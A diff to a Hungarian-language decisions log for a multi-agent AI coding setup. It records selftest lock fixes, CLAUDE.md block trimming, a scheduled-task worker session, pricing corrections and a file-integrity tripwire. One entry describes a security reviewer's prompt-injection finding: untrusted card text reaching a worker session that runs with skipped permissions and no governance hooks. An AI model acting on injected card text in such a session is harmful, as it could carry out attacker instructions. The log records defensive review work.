@@ -44780,6 +44780,3003 @@ verzió-eltérés maga előzetes/kívül esik ezen a kártyán.
 `src/__tests__/repomix-wrapper-guard.test.ts`.
 Gate-SHA: lásd a kártya 4b69cf3a REVIEW kommentjét
 
+## 2026-12-07 -- fleet-test-result-cache.selftest: real-invocation false-FAIL nested a fleet-lock holder alatt (kártya b2c8666d)
+
+**Döntés:** a selftest real-invocation eseteit (Part B) úgy javítottuk, hogy ne hamisan bukjanak
+el, amikor maga a selftest egy már futó fleet-lock-tartó alatt, beágyazva fut (pl. egy gate saját
+teljes suite-futásának egy teszt-fájljaként). Gyökér-ok (MikroB 29412 lock-log bizonyíték): a
+régi hívások `--ref` nélkül futottak, ezért a valódi CLI minden hívásnál a megosztott
+`/home/neon/marveen` fa AKTUÁLIS HEAD-jéből számolta a TARGET-et -- egy másik ügynök egyidejű
+checkout/land művelete két hívás között elcsúsztathatta ezt, hamis cache-MISS-t okozva. MISS
+esetén a valódi CLI feltétel nélkül lefoglalja a LOCK_FILE-t (a kártya 2f0c7d24 szándékosan tette
+ezt a zárat a befecskendezett fától függetlenné), így ha a selftest a zárat már tartó folyamat
+ALATT fut beágyazva, a valódi hívás a SAJÁT ősére sorban áll, és a selftest saját `timeout 20`-ja
+öli meg (rc=124) -- hamis FAIL, semmi köze a cache-logikához. Ez blokkolt három landolást
+(1f655009 x2, 08f024cd x2, 0589b2d6 x1).
+
+**Hogyan:** `--ref "$HEAD_SHA"` rögzítve minden valódi CLI-hívásnál, hogy a TARGET ne csúszhasson
+el futás közben. Új `lock_probe_busy()` segédfüggvény (nem-blokkoló flock-próba, azonnali
+feloldással, az already-meglévő `--lock-path`/`--cpu-slot-path` "ask is free" mintáját követve):
+ha a valódi zár épp foglalt, a real-invocation eset SKIP-pel jelzi az okot, nem próbálja meg a
+hívást és nem versenyez a saját ősével. Új Part C regressziós teszt (eldobható fixture-zárral,
+SOHA a valós globális zárral -- "never bypass fleet-test.sh's lock on the shared tree"): bizonyítja
+a busy/free detektálást ÉS hogy a guard-olt alak terhelés alatt SKIP-pel, nem a 20s timeout-ig
+várakozik. Mutáció-tesztelve: a guard `false`-ra cserélése pirosra fordítja a regressziós esetet
+(NESTED_SKIPPED=0, elapsed=20s) -- és mellékesen, élőben is megerősítette a valós globális zár
+ellen (az a mutáns futás tényleg sorba állt és timeout-olt).
+
+**Ellenőrzés:** `bash store/fleet-test-result-cache.selftest.sh` -> 53/53 PASS (korábban 49/0),
+3x tiszta futás, nincs flake. Csak ez az egy fájl módosult (`store/fleet-test.sh` érintetlen).
+
+**Nincs benne:** a `fleet-test.sh` valódi lock/queue szemantikája (LOCK_FILE, LOCK_WAIT_SECONDS,
+land-prioritás felülírás) változatlan -- ez a kártya a SELFTEST saját hamis-pozitívját javítja,
+nem a valódi sor újratervezése.
+
+**Ki döntött:** backend (gyökér-ok + javítás); MikroB (dispatch, msg 29412, lock-log bizonyíték).
+**Hivatkozás:** kártya b2c8666d; kártya 0589b2d6 (a land, amin ez először felbukkant); kártya
+2f0c7d24 (a LOCK_FILE-t a befecskendezett fától függetlenné tevő korábbi döntés).
+Gate-SHA: lásd a kártya b2c8666d REVIEW kommentjét
+
+## 2026-12-07 -- fleet-test-result-cache.selftest: a lock_probe_busy SKIP-guard eltávolítva a real-invocation HIT-esetekről (kártya b2c8666d, 2. kör, CYBERSEC NO-GO 43595)
+
+**Döntés:** a fenti (ugyanazon napi) bejegyzésben leírt `lock_probe_busy()` SKIP-guard a két
+real-invocation cache-HIT esetről (Part B) törölve, mert CYBERSEC F-1 (NO-GO 43595) rámutatott: egy
+valódi cache-HIT a `fleet-test.sh` CPU-slot várakozása és a fa-flockja ELŐTT lép ki (a fájl saját
+megjegyzése: "a cache hit needs neither"), tehát a SKIP-guard a HIT-úton SEMMIT nem védett -- csak
+törölte a HIT->exit-státusz átvitel egyetlen futását pont ott, ahol minden gate/land beágyazva
+futtatja (a zárat ekkor az ŐS tartja). CYBERSEC saját mutánsa (a cache-replay logika
+`exit "$cached_status"` -> `exit 0`) ezt élesben bizonyította: zárral szabadon elkapva, zárral
+tartva túlélte.
+
+**Hogyan:** a két real-invocation HIT-eset most feltétel nélkül fut; az egyetlen elfogadott SKIP a
+`fleet-test.sh` saját explicit `die(3)` "timed out ... waiting for the fleet suite lock" üzenete
+(`FLEET_TEST_LOCK_WAIT=2`-vel korlátozva), nem egy következtetett probe. A Part C regresszió
+hiba-ága (korábban a valódi `$SRC`-t hívta a valós globális zár ellen, ha a probe hibásan "free"-t
+jelzett) most csak `bad`-et hív, `$SRC`-t nem. Új Part D: mutáció-tesztelt regresszió, amely a
+HIT->exit-státusz átvitelt egy eldobható scratch git repóra célzott `fleet-test.sh`-másolattal és
+egy eldobható scratch zárral (SOHA a valós `/home/neon/marveen-test.lock`-kal) ellenőrzi, mind zár
+nélkül, mind egy másik folyamat által valóban tartott zár mellett.
+
+**Ellenőrzés:** `bash store/fleet-test-result-cache.selftest.sh` -> 58/58 PASS (korábban 53/53),
+3x tiszta futás. Élőben is lefuttatva, amíg a VALÓS globális `/home/neon/marveen-test.lock`-ot egy
+másik ügynök egy független futása tényleg tartotta (nem-zavaró `flock -n` próbával ellenőrizve
+előtte/utána) -- a HIT-esetek lefutottak és zöldek lettek, nem SKIP-eltek. `git diff --stat` az
+előző Gate-SHA (dde4581c9) óta: csak `store/fleet-test-result-cache.selftest.sh` módosult.
+
+**Nincs benne:** a `fleet-test.sh` valódi lock/queue szemantikája továbbra is változatlan.
+
+**Ki döntött:** backend (javítás); cybersec (NO-GO 43595, Fix-Direction).
+**Hivatkozás:** kártya b2c8666d.
+Gate-SHA: lásd a kártya b2c8666d REVIEW kommentjét (2. kör)
+
+## 2026-12-07 -- fleet-test-result-cache.selftest: a valós landoláson bukott 2. kör javítva -- CPU-slot várakozás is korlátozva, Part D hiányzó sibling-fájljai pótolva (kártya b2c8666d, 3. kör)
+
+**Döntés:** a 2. kör valódi landoláson (marveen-land.sh, `land-b2c8666d-20261207.log`) elbukott két
+okból: (1) egy valódi cache-MISS (L-1, lockfile-hash elcsúszás a land saját élő checkout-ja alatt)
+a CPU-slot várakozási szakaszba futott bele, amit a 2. kör NEM korlátozott (csak a fa-zár
+várakozását `FLEET_TEST_LOCK_WAIT=2`-vel) -- a CPU-slot ciklus első `sleep`-je feltétel nélkül a
+teljes `MIKROB_SUITE_POLL_S` (alapért. 20s), így a külső `timeout 20` megölte, mielőtt a
+wait-max egyáltalán kiértékelődött volna; (2) a Part D scratch-másolata a `fleet-test.sh` két
+sibling-fájlját (env-compat-lib.sh, kanban-comment-lib.sh) a SAJÁT könyvtárából forrásolja
+(`BASH_SOURCE[0]` dirname), amit egy puszta `$TMP`-be másolt kópia nem lát -- ez okozta mind a négy
+Part D eset "No such file or directory" hibáját a valós landoláson.
+
+**Hogyan:** a real-invocation hívásokhoz `MIKROB_SUITE_WAIT_MAX_S=2` és `MIKROB_SUITE_POLL_S=1` is
+hozzáadva (a fa-zár korlátjával együtt), és a SKIP-detektálás kiterjesztve a CPU-slot die(3)
+üzenetére ("no shared CPU slot after") is. Élőben ellenőrizve: egy scratch `CPU_LOCK_PREFIX`-re
+célzott, mind a 3 slotot egy másik folyamattal lefoglaló szimuláció 2s alatt pontosan a várt
+üzenettel tér vissza (SOHA a valós `CPU_LOCK_PREFIX` ellen). Part D javítás: a két sibling-fájl
+most átmásolódik a scratch script mellé.
+
+**Ellenőrzés:** `bash store/fleet-test-result-cache.selftest.sh` -> 58/58 PASS, 3x tiszta futás,
+plusz a fenti élő CPU-slot-szimuláció. Csak ez az egy fájl módosult.
+
+**Nincs benne:** a `fleet-test.sh` valódi lock/queue/CPU-slot szemantikája továbbra is változatlan.
+
+**Ki döntött:** backend (javítás, a valós landolás hibanaplója alapján).
+**Hivatkozás:** kártya b2c8666d.
+Gate-SHA: lásd a kártya b2c8666d REVIEW kommentjét (3. kör)
+
+## 2026-12-07 -- fleet-test-result-cache.selftest: FLEET_TEST_NO_CACHE/PRIORITY/AGENT inherited from marveen-land.sh clobbered every nested HIT (kártya b2c8666d, 4. kör)
+
+**Döntés (javítás CYBERSEC NO-GO 43606 F-1 alapján, GO 43600 visszavonva):** `marveen-land.sh`
+a teljes land futásra exportálja `FLEET_TEST_NO_CACHE=1`, `FLEET_TEST_PRIORITY=land`,
+`FLEET_TEST_AGENT=<agent>`-et (marveen-land.sh:1751/1756/1764), amit sem a `fleet-test.sh`, sem a
+vitest harness nem töröl, mielőtt ez a selftest beágyazva, a land saját suite-jának egy fájljaként
+lefut -- így MINDEN nested real-invocation eset DETERMINISZTIKUS cache-MISS-be futott, nem a 3.
+kör által feltételezett ritka L-1 (lockfile-hash-elcsúszás) esetbe. **Javítás a 3. kör
+DECISIONS-bejegyzésén:** az ottani "L-1 lockfile-hash drift" magyarázat a valós landolási
+hibára HELYTELEN volt -- cybersec mérése szerint a tényleges ok ugyanez a NO_CACHE-öröklés, csak
+a 2. körben a zár-várakozásba, a 3. körben pedig (a zárvárakozás már korlátos volt) a CPU-slot
+várakozásba futott bele; a 3. kör FIX 1 (a várakozás korlátozása) helyes és szükséges maradt, csak
+a gyökér-okot nem ő adta, hanem ez a bejegyzés.
+
+**Hogyan:** a selftest tetején (a `set -uo pipefail` után) egy szimulált export+unset pár: a
+land öröklését szimulálva exportáljuk, majd rögtön töröljük mindhárom változót, így MINDEN futás
+(önálló vagy beágyazott) önteszteli ezt a regressziót. A Part D "held" ága most mind a 3 scratch
+CPU-slotot is lefoglalja egy másik folyamattal (korábban csak a fa-zárat), a `run_scratch_cli()`
+pedig `MIKROB_SUITE_LOCK_PREFIX`-et egy scratch útvonalra célozza (L-3 rész-javítás: korábban a
+valós globális CPU-slot-fájlokra esett volna vissza). A Part B-ben egy új, néma dupla-SKIP elleni
+ellenőrzés: ha mindkét real-invocation HIT-eset SKIP-el, az FAIL, nem csendes "ok" -- a mutant H
+(HIT soha nem fut) így nem bújhat el teljesen a Part B mögött.
+
+**Ellenőrzés:** `bash store/fleet-test-result-cache.selftest.sh` -> 59/59 PASS, 3x tiszta futás.
+MUTÁCIÓ (a fix visszavonása, az `unset` sor eltávolítva egy ideiglenes, soha nem commitolt
+másolaton): 51/5 FAIL, pontosan a cybersec mérte 51/4-hez illő mintával (RC=3 "all 3 shared CPU
+slot(s) busy" a held ágon; a free ágon egy valós checkout-kísérlet, amit a VALÓS `/home/neon/
+marveen-test` zár/CPU-slot kontenciója állított meg gyorsan -- a mutáns-másolat azonnal törölve,
+semmi nem maradt futva, a valós zár állapota ellenőrizve változatlan).
+
+**Nincs benne:** a `fleet-test.sh` és a `marveen-land.sh` valódi env-export logikája változatlan;
+a Part D scratch-másolata még a valós `TEST_TREE`/`MARVEEN_MAIN` alapértékeket használja checkout
+útvonalon (L-3, cybersec LOW, nem blokkoló -- ez a kör csak a CPU-slot-fájl prefixet tette scratch-
+hermetikussá, a `TEST_TREE`-t nem).
+
+**Ki döntött:** backend (javítás); cybersec (NO-GO 43606, Fix-Direction).
+**Hivatkozás:** kártya b2c8666d.
+Gate-SHA: lásd a kártya b2c8666d REVIEW kommentjét (4. kör)
+
+## 2026-12-06 -- CLAUDE.md generált blokkok szűkítése trigger mögött (kártya 1f655009)
+
+**Döntés:** 4 generált CLAUDE.md-blokk (`mcp-list-channel`, `agent-id-header`, `memory-search-label`, `autonomy-wiring` -- ez utóbbi csak a gyökér agensnél) Long/Short + legacy-flag mintára állt (kártya 2ec21127 mintája): alapértelmezés a Short (rövid egy sor + link a `docs/rules/`-ba), a Long (eredeti, változatlan szöveg) a `CLAUDE_MD_LEGACY_GENERATED_BLOCKS` env-flaggel byte-azonosan visszaállítható. A `message-close` blokk csak szóhasználati javítást kapott (a gyökér `--result-stdin` szövege igazodott az al-ügynök már javított szövegéhez), a tartalom mérete nem változott.
+
+**Miért NEM lett 4 másik blokk és a `background-checkpoint` is szűkítve, a CYBERSEC PRE-REVIEW 43182 és a prompty spec v3 táblája ellenére:** a spec v3 azt állította, hogy ezek a sub-agent formánál "kiesnek, mert már van kézzel írt core". Ez minden ellenőrzött sorra HAMISNAK bizonyult -- a sub-agent CLAUDE.md fájlok generáltak, nincs kézzel írt mentő szövegük:
+- `skills-path-trap`: `ensureSkillsPathTrapSection` a gyökéren MÉG aktívan önjavító (ternary, nem no-op), és a teszt 6+ asszerciós ponton rögzíti a teljes gyökér-szöveget.
+- `system-directive-auth`: a saját tesztje jelenleg a gyökér statikus blokkját a generátor TELJES kimenetéhez köti -- a 43182 saját P2-példája ("egy injekció-védelem egészben marad inline, a trigger csak bónusz").
+- Lokális LLM (`local-first`): a teszt saját komment-szövege szerint "egy emlékeztető, hogy használd a helyi modellt, semmit nem mozdít" -- a négy teszt-kategória, a pontos hívás, DRAFT, authz és a 3-sikertelen retry-limit névvel rögzített.
+- `background-checkpoint`: NINCS `store/rule-triggers.json` v2 bejegyzés `run_in_background`-ra, tehát nincs élő trigger, ami a részletet átvenné -- a 43182 P1 szabálya szerint ez sosem volt biztonságos szűkítés. Egy próba-Short forma mérhetően KÉT valódi imperatívuszt dobott el (a háttér-alügynök briefjébe a mentett fájl útja; egy mutató-sor a kártyán/HANDOFF.md-ben, hol a mentett rész és mi a következő lépés) -- visszavonva (kommit `0048edd27`), a blokk visszaállt a teljes, szűkítetlen szövegre.
+
+**Ellenőrzés:** per-blokk karakterszám mérve közvetlen builder-hívással (nem fájl-diffelve, az `agents/` git-ignorolt); a 4 ténylegesen szűkített blokk + a gyökér `autonomy-wiring` mérése a 43442/43459 kommentekben. `claude-md-split-reachability-check.py` minden kommit után futott: 0 hiányzó sor, 0 index-struktúra probléma. 6 kommit a kártya ágán (NEM 7 -- a 43442-es REVIEW téves számot adott, MikroB javította, komment msg_id:29265), a `docs/rules/.reachability-baseline.json` `accepted_missing_lines` 5 új sort kapott (NEM 7, ugyanaz a javítás).
+
+**Ki döntött:** mikrob (eredeti dispatch msg_id:29221, CYBERSEC PRE-REVIEW 43182 pre-review-je, a számkorrekció msg_id:29265); backend3 (a szűkítés + a 4 blokk visszavonásának/meghagyásának indoklása, a spec v3 tévesnek bizonyult sorainak felfedése, komment 43440).
+
+**Hivatkozás:** kártya 1f655009; komment 43182 (CYBERSEC PRE-REVIEW), 43440 (spec v3 korrekció), 43442/43459 (REVIEW-k), 43457/43458 (QA PASS / CYBERSEC GO feltételes HC-1); `/home/neon/marveen/agents/prompty/work/ca3ef56e/v2/generator-spec-1f655009.v3.md`; `src/web/agent-scaffold.ts` (`buildAutonomyBody`, `buildBackgroundCheckpointBody`, stb.).
+
+## 2026-12-06 -- Kártya abb5785b: dedikált sched-worker session a csendes mechanikus ütemezett
+feladatokhoz, repo-sync-deploy marad mikrob-on
+
+**A döntés:** a mikrob-worker/mikrob-worker-fast (ctxSlow/ctxFast) megosztott, sentinel-fájl-
+protokollos session-ök helyett ÚJ, dedikált `ctxSched` worker-kontextus épült (saját tmux session,
+saját home/config dir, Sonnet 5 / medium pin) -- a megosztott session-ök újrahasználása ütközött
+volna a runViaWorker egyszeri-szöveggenerálási hívásaival ugyanazon a pane-en. A session nem
+service-managed (nincs systemd/watchdog.sh/channel-monitor-kaszkád), ezért a schedule-runner saját
+self-heal hívást kapott (`ensureSchedWorkerSession()`, idempotens), majd egy bekorlátozott
+(`SCHED_WORKER_FALLBACK_AFTER_MISSES=3`) visszaesés-logika: ha a worker session tartósan lent
+marad, az adott előfordulés mikrob valódi fő (channels) session-jén megy ki, nem vár a végtelenségig.
+
+**A 11 jelölt kártyából 10 mozdul, 1 marad mikrob-on:** repo-sync-deploy KIVÉVE -- valódi production
+döntést tartalmaz (SSH a VPS-re, rollback vs. Petinek-eszkalálás egy sikertelen smoke-teszt után),
+nem mechanikus lépés, és mikrob-on tartása olcsó (csendes, amíg nincs tényleges landolás/deploy).
+MikroB döntése (üzenet 29060).
+
+**Csatorna-tulajdonlás lelet (a kártya saját grilling-kérdése, most igazoltan):** a worker session
+nem tölti be a Telegram/Slack plugint (`WORKER_DISABLED_PLUGINS`), tehát 7 jelölt feladat SKILL.md-
+jében közvetlenül beégetett "Telegram reply chat_id" utasítás a worker-re mozgatva hangtalanul
+elveszne (nincs mire hívni a tool-t). A javítás: a 6 mozduló (repo-sync-deploy nélkül) feladat
+eszkalációs lépése inter-agent üzenetre vált mikrobnak (`[SCHED-ALERT <feladat>]` prefix, már élő
+konvenció, lásd agent-skill-drift-sync, üzenet 29040) -- ez a LÉTEZŐ eszkalációs út, nem új
+mechanizmus: a message-router.ts kizárja MAIN_AGENT_ID-t a generikus agentSessionName()-cache-ből,
+tehát a mikrobnak címzett üzenet mindig a valódi channels session-be megy, függetlenül attól, melyik
+session futtatta a feladatot.
+
+**Relatív útvonal lelet:** 2 feladat (recovery-checkpoint-daily, gpu-driver-check 3. pontja) relatív
+scriptútvonalat használ, ami a mikrob fő session cwd-jét (`/home/neon/marveen`) feltételezi -- a
+worker saját home/cwd-je (`~/.mikrob-worker-sched`) más, tehát a relatív hívás a worker-en hibázna.
+Javítás: abszolút útvonalra cserélve a batch-ben.
+
+**Ki döntött:** MikroB (Peti 15294/15296 jóváhagyása alapján, kártya abb5785b leírása); a channel-
+ownership és relatív-útvonal lelet backend2 méréséből (REVIEW, komment 43230), a repo-sync-deploy
+kizárás MikroB döntése (üzenet 29060), az eszkaláció-átírás szövege backend2 draftja, MikroB
+jóváhagyásával (üzenet 29063).
+**Hivatkozás:** kártya abb5785b; branch fix/sched-worker-session-abb5785b, Gate-SHA
+3d49df43d6dc85b57a2cbf5602b2acda0beb4261; `src/web/agent-worker.ts` (ctxSched,
+schedWorkerSessionName, ensureSchedWorkerSession); `src/web/schedule-runner.ts`
+(resolveTaskTarget, SCHED_WORKER_FALLBACK_AFTER_MISSES, schedWorkerMissStreak); üzenetek
+29052/29057/29059/29060/29062/29063.
+
+## 2026-12-06 -- Kártya abb5785b: fix-kör CYBERSEC NO-GO 43240-re, kanban-planned-retriage is
+mikrob-on marad
+
+**A döntés:** a sched-worker fallback (fenti bejegyzés) a session/host-ot MAIN_CHANNELS_SESSION-re
+állította át, de visszaesett az ÁLTALÁNOS auto-start blokkba, amely startAgentProcess(MAIN_AGENT_ID)-
+et hívta -- az "Agent not found"-ot ad a fő ágensre (nincs agents/<id> mappája), tehát a fallback
+sosem kézbesített (CYBERSEC mérése: 8 kísérlet, 0 elküldött prompt). Javítás: egy
+`fellBackToMainSession` jelző, ami a fallback-ág után kihagyja az általános auto-start blokkot (a
+fallback célsession már igazoltan létezik). Az ensureSchedWorkerSession() hívás a trip UTÁN is
+megy minden kísérletnél (korábban csak előtte), hogy a worker visszajöhessen és a streak
+nullázódhasson.
+
+**A 11 jelölt kártyából most 9 mozdul, 2 marad mikrob-on:** a korábbi repo-sync-deploy mellett
+kanban-planned-retriage IS kimarad -- CYBERSEC F-6 lelete (NO-GO 43240): a feladat bizalmatlan
+kártyaszöveget olvas az API-n, a worker session pedig --dangerously-skip-permissions móddal fut,
+a projekt governance hook-jai (self-pace gate, cd-chain guard, secret/key guard-ok) nélkül --
+támadó által befolyásolható szöveg becsatornázása egy hook nélküli sessionbe a legmagasabb
+hatású út, amit CYBERSEC talált. A maradék 9 jelölt csak fix scriptet vagy fix API-olvasást futtat
+(CYBERSEC saját elfogadási feltétele a mozgatásukra).
+
+**Ki döntött:** MikroB (üzenet 29084), CYBERSEC NO-GO 43240 F-6 lelete alapján.
+**Hivatkozás:** kártya abb5785b; branch fix/sched-worker-session-abb5785b, Gate-SHA
+7429175d1a6e927e09c3ae75c70b2f5fbf0dcdb0; `src/web/schedule-runner.ts` (fellBackToMainSession);
+`src/__tests__/schedule-runner-sched-worker-fallback.test.ts`; üzenet 29084; CYBERSEC NO-GO 43240.
+
+## 2026-12-07 -- Kártya abb5785b: sched-worker tick self-heal async fire-and-forget, fix-kör
+CYBERSEC NO-GO 43593-ra
+
+**A döntés:** a scheduler tick saját fire-path-jéből hívott ensureSchedWorkerSession() eredetileg
+synchron execFileSync-láncot futtatott (tmux new-session, claude --version próba) -- ez a
+scheduler-tick-nonblocking guard (kártya 92e2bb1b) által tiltott mintázat, mert a kártya saját
+schedule-runner.ts importja (agent-worker.ts) most már a tick-path fájlhalmaz része. Javítás:
+promisify(execFile)-alapú async self-heal (startWorkerSessionForAsync), egyetlen in-flight
+latch-csel (ne induljon két tmux session egymást átfedő tick-eken), és a schedule-runner.ts
+importja egy új, szinkron hívás nélküli src/web/sched-worker-launcher.ts-re váltott, hogy az
+agent-worker.ts saját, nem-tick-útvonali szinkron hívásai (5 másik startWorkerSessionFor
+hívási pont, boot/restart) ne essenek a guard hatálya alá.
+
+CYBERSEC NO-GO 43593 egy kör alatt javítva: F-1 (az async másolat elvesztette a
+DISABLE_AUTOUPDATER klózt) -- egy megosztott buildWorkerLaunchCommand épít a launch stringet
+mindkét útnak, hogy ne tudjanak szétcsúszni; F-2 (a tick-path guard nem látja ezt a saját async
+láncot a launcher-indirekción át) -- közvetlen forrás-szelet pin, elfogadott korlátos
+maradványokkal (tmux list-sessions, `which claude`) a teszt fejében megnevezve; F-4 (sikertelen
+indítás esetén a latch marad) -- pin teszt, hogy egy hibás próba után a latch felszabadul és a
+következő hívás új, önálló próbát indít.
+
+**Ki döntött:** CYBERSEC NO-GO 43593 Fix-Direction-je, backend2 végrehajtva.
+**Hivatkozás:** kártya abb5785b; branch fix/sched-worker-session-abb5785b, Gate-SHA
+d09e9ad63a0296c61df2221244819269070db4cd; `src/web/agent-worker.ts` (startWorkerSessionForAsync,
+buildWorkerLaunchCommand, ensureSchedWorkerSession, schedWorkerSelfHealInFlight); új
+`src/web/sched-worker-launcher.ts`; `src/web/schedule-runner.ts` (import switch); új
+`src/__tests__/sched-worker-self-heal-nonblocking.test.ts`; CYBERSEC NO-GO 43593.
+
+## 2026-12-07 -- model-pricing-weekly-check: claude-fable-5-2 missing + fable/mythos 5.1 cache-read multiplier wrong (kártya 72c4aea1)
+
+**Döntés:** a `model-pricing-weekly-check` ütemezett feladat (kártya 270e3ef4) két valódi eltérést talált a `src/costops/model-pricing.ts` és a `web/app-token-usage.js` árazási tábláiban a hivatalos árlistához (platform.claude.com/docs/en/about-claude/pricing, lekérve 2026-12-07) képest:
+1. `claude-fable-5-2`-nek 669 valódi sora van a `store/claudeclaw.db` `token_usage` táblában, de SEMMILYEN ár-sor nem létezett rá (TS: `estimateCostUsd` null-t adott; JS: a `tuPriceForModel` prefix-matchere `default`-ra esett, 3/15 -- durván rossz egy 8/40-es modellre).
+2. `claude-fable-5-1` cache-olvasási szorzója MINDKÉT táblában rossz volt: a sztenderd 0.1x-et használta (JS: cr=1.00), de a hivatalos oldal lábjegyzete szerint a Fable/Mythos 5.1 ÉS 5.2 egy speciális 0.025x szorzót használ -- a sima Fable 5/Mythos 5 helyesen marad a sztenderd 0.1x-en.
+
+**Hogyan:** mindkét táblába felvéve: `claude-fable-5-2` (in 8.0/out 40.0, cr-szorzó 0.025), `claude-mythos-5-2` és `claude-mythos-5-1` (még nincs a `token_usage`-ban, de a hivatalos oldal felsorolja, és az `opus-4-5`/`haiku-3-5` 2026-08-17-i mintáját követve előre felvéve, hogy egy jövőbeli hívás ne essen vissza null/`default`-ra). `claude-fable-5-1` cr-szorzója javítva 0.1x -> 0.025x-re.
+
+A `web/app-token-usage.js`-ben a `claude-fable-5-2` kulcs felvétele egy ÉLES regressziót is felfedett a `tuPriceForModel()` naiv `startsWith`-alapú leghosszabb-prefix illesztésében: egy dátum-bélyeges sima `claude-fable-5-<8 számjegy>` azonosító ettől a ponttól téves egyezést adott a hosszabb `claude-fable-5-2` kulccsal, mert minden 20xx-es dátum-utótag `2`-vel kezdődik (`'claude-fable-5-20261101'.startsWith('claude-fable-5-2')` igaz). Javítás: a `tuPriceForModel` most a TS oldal `stripDateSuffix`-ával megegyező módon előbb leválasztja a záró `-YYYYMMDD` dátum-utótagot, csak azután illeszt prefixre.
+
+**Ellenőrzés:** célzott `npx vitest run src/__tests__/costops-model-pricing.test.ts src/__tests__/token-usage-pricing-fallthrough.test.ts` -> 33/33 PASS; `npx tsc --noEmit` tiszta. MUTÁCIÓ (a dátum-leválasztó javítás visszavonása egy ideiglenes, soha nem commitolt másolaton): az új CONTROL teszt pirosra váltott (`cr` 1.00 helyett 0.2-t adott) -- megerősítve, hogy a javítás load-bearing, nem kozmetikus.
+
+**Nincs benne:** a `claude-mythos-5-1`/`claude-mythos-5-2` sorok még nem bizonyítottak élő `token_usage` adattal (előkészítő felvétel); a `tuPriceForModel` egyéb, korábbi prefix-ütközései (opus-4-5/4-8, haiku-3-5) változatlanok, ezt a kört nem érintették.
+
+**Ki döntött:** backend (javítás, az ütemezett feladat saját futása).
+**Hivatkozás:** kártya 270e3ef4 (szülő, heti ellenőrzés), kártya 72c4aea1 (ez a javítás); hivatalos forrás: https://platform.claude.com/docs/en/about-claude/pricing (lekérve 2026-12-07).
+Gate-SHA: lásd a kártya 72c4aea1 REVIEW kommentjét (ez a DECISIONS.md-commit a fix-commit, 8c835b2ee, UTÁN jön, saját sha-val)
+
+## 2026-12-07 -- freellm-catalog-sync.sh: admin-session reauth was clobbering the shared /v1 unified key (kártya 385a5f24)
+
+**Döntés:** `store/freellm-catalog-sync.sh` (az `freellmapi-catalog-weekly` ütemezett feladat) az admin-session lejáratakor végzett re-login után a kapott SESSION tokent eddig az `/home/neon/.config/freellmapi/auth-token` fájlba írta -- ugyanabba a fájlba, amit a `freellm-call.sh` az egységes `/v1` API-kulcsként olvas. Minden heti futás, ami lejárt sessiont talált, felülírta az egységes kulcsot, és minden `freellm-call.sh` hívás 401-et adott, amíg valaki manuálisan nem állította vissza (mérve 2026-12-07, pontosan ez történt 08:15-kor, blokkolva a 7b200ed4 kártya 4. kérését).
+
+**Hogyan:** új `ADMIN_SESSION_FILE` (alapérték `/home/neon/.config/freellmapi/admin-session`, 0600, mktemp+mv -- ugyanaz a minta, csak más cél) -- a sync ettől fogva KIZÁRÓLAG ezt olvassa/írja, az `AUTH_TOKEN_FILE`-t egyáltalán nem érinti (nem olvassa, nem írja). Egy hiányzó/üres admin-session fájl normális, kezelt állapot (az első hívás 401-et kap, a `reauth()` belép és felveszi a fájlt), nem kemény hiba. A `freellm-call.sh` változatlan.
+
+**Ellenőrzés:** `bash store/freellm-catalog-sync.selftest.sh` -> 13/13 PASS (2 új asszerció: az egységes-kulcs fixture fájl TARTALMA és MÓDOSÍTÁSI IDEJE is változatlan egy reauth-ciklus után). MUTÁCIÓ (az eredeti hiba visszaállítva egy ideiglenes, soha nem commitolt másolaton -- a `reauth()` ismét az `AUTH_TOKEN_FILE`-ba írt): mind a 4 új/módosított asszerció pirosra váltott, pontosan a mért incidens alakjával. Élő, csak-olvasó ellenőrzés (nincs írás): `store/freellm-call.sh --validate-key` -> rc=0, az éles egységes kulcs jelenleg sértetlen.
+
+**Nincs benne:** a `freellmapi-catalog-weekly` ütemezett feladat PINNELT script-sha-jának frissítése a re-gate után (a kártya saját "Követelmények" sora kéri) -- ez ütemezés/dispatch terület, ami egy sub-agensnek ezen a hoston a self-pace governance-kapu által kifejezetten TILTOTT; MikroB dolga a REVIEW szerint.
+
+**Ki döntött:** backend (javítás, a kártya saját spec-je alapján).
+**Hivatkozás:** kártya 385a5f24; Gate-SHA: lásd a kártya REVIEW kommentjét.
+## 2026-12-06 -- Execution-surface tripwire: sha256 manifest + WORM hash-chain + off-box napi digest (kártya 08f024cd)
+
+**Döntés:** új `store/execution-surface-tripwire.py` eszköz, a 8eca67f0 RedHat-mérés mitigáció
+#3-ának megvalósítása: a hookok, settings, skillek (MIND, nem csak a vendoroltak), `dist/`,
+`store/*.sh` és `.git/hooks` sha256-manifestje most egy WORM hash-lánccal van rögzítve, amit egy
+napi, off-box Telegram-digest horgonyoz le -- egy same-UID támadó, aki a lokális manifestet
+átírja, ettől nem tudja visszamenőleg eltüntetni a lenyomatot. Önálló eszköz, NEM a
+`vendored-skill-integrity.py` kiterjesztése: az utóbbi a vendorolt skilleket a claimed upstream
+commit ellen ellenőrzi, ez viszont a teljes execution-surface-t a SAJÁT korábbi lokális
+állapotához méri -- más kérdés, más eszköz, a döntés indoklása a script saját docstringjében is
+szerepel.
+**Hogyan:** a re-baseline KIZÁRÓLAG a két már megbízott írási úton (`marveen-land.sh` sikeres
+landolás vége, `update.sh` sikeres, egészség-ellenőrzött finalizer-ág vége) történhet
+(`--rebaseline`) -- a `--check` sosem ír, csak összehasonlít, ez adja AC2 feltétel-nélküli
+garanciáját. Symlink-bejegyzés a `vendored-skill-integrity.py`-ból átvett konvencióval
+(`"symlink:" + readlink`), `__pycache__` viszont TELJESEN kizárva (eltérő indoklással, lásd a
+script docstringjét: a hookok nem vendorolt skillek, a bytecode a rendes interpreter-használattal
+is újragenerálódik). A `--selftest` be van vezetve a `src/__tests__/store-selftests-all-run.
+test.ts` hand-kept `MODE_SELFTESTS` regiszterébe -- ez zárja az "írva, commitolva, zöldnek néz ki,
+sosem fut" hézagot. Az órás heartbeat és a napi digest promptja a `docs/scheduled-task-prompts/`
+alatt készült el, MikroB saját scheduled-task regisztrálásával él (a dispatch-ben MikroB kérte,
+hogy a kimenő Telegram-üzenet a meglévő ütemezett-feladat útján menjen, ne én küldjem).
+**Ellenőrzés:** `python3 -m py_compile` tiszta; `--selftest` → `selftest: 10 checks, 0 failed`;
+éles futás az élő installon (`/home/neon/marveen`, 5106 fájl, <1s) `--check`/`--rebaseline`/
+`--digest`-tel, utána a teszt-állapot visszatakarítva. `tsc --noEmit` tiszta. A guard-teszt
+specifikus belépése (`npx vitest run src/__tests__/store-selftests-all-run.test.ts -t
+"execution-surface-tripwire"`) 1/1 zöld, 296ms; a strukturális regisztrációs ellenőrzés
